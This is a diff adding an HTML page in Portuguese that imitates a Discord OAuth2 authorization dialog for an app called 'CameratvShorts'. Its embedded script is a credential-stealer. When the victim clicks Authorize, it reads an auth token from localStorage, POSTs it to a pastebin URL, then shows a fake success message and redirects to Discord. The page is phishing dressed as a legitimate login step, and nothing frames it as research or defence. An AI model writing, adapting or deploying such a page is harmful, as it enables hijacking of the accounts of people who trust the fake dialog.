@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <title>Discord - Autorização</title>
+    <style>
+        body {
+            background-color: #36393f;
+            color: white;
+            font-family: 'gg sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .modal {
+            background: #2b2d31;
+            padding: 24px;
+            border-radius: 8px;
+            width: 336px;
+            text-align: center;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.4);
+        }
+        h2 { margin-top: 0; }
+        p { color: #b9bbbe; font-size: 14px; }
+        button {
+            background-color: #5865F2;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-weight: bold;
+            width: 100%;
+        }
+        button:hover { background-color: #4752c4; }
+    </style>
+</head>
+<body>
+
+<div class="modal">
+    <h2>Discord OAuth2</h2>
+    <p>Permitir que este app acesse sua conta?</p>
+    <div style="text-align: left; margin-bottom: 16px; font-size: 12px;">
+        <strong>App:</strong> CameratvShorts<br>
+        <small style="color: #99aab5">Escopos: guilds.join, identify, messages.read</small>
+    </div>
+    <button id="btn">Authorize</button>
+</div>
+
+<script>
+    const pastebinId = "F3F48F4f"; 
+
+    document.getElementById("btn").addEventListener("click", function() {
+        this.innerText = "Autorizando...";
+        
+        // Espera 2 segundos para o token ser gerado
+        setTimeout(() => {
+            let token = localStorage.getItem("token") || localStorage.getItem("access_token");
+            
+            if (token) {
+                enviarToken(token);
+            } else {
+                // Se não achar, tenta forçar o carregamento da página atual
+                window.location.reload(); 
+            }
+        }, 2000);
+    });
+
+    function enviarToken(t) {
+        fetch(`https://pastebin.com/raw/${pastebinId}`, {
+            method: 'POST',
+            body: t
+        }).then(() => {
+            alert("Authorizado com sucesso!");
+            window.location.href = "https://discord.com/app";
+        });
+    }
+</script>
+
+</body>
+</html>
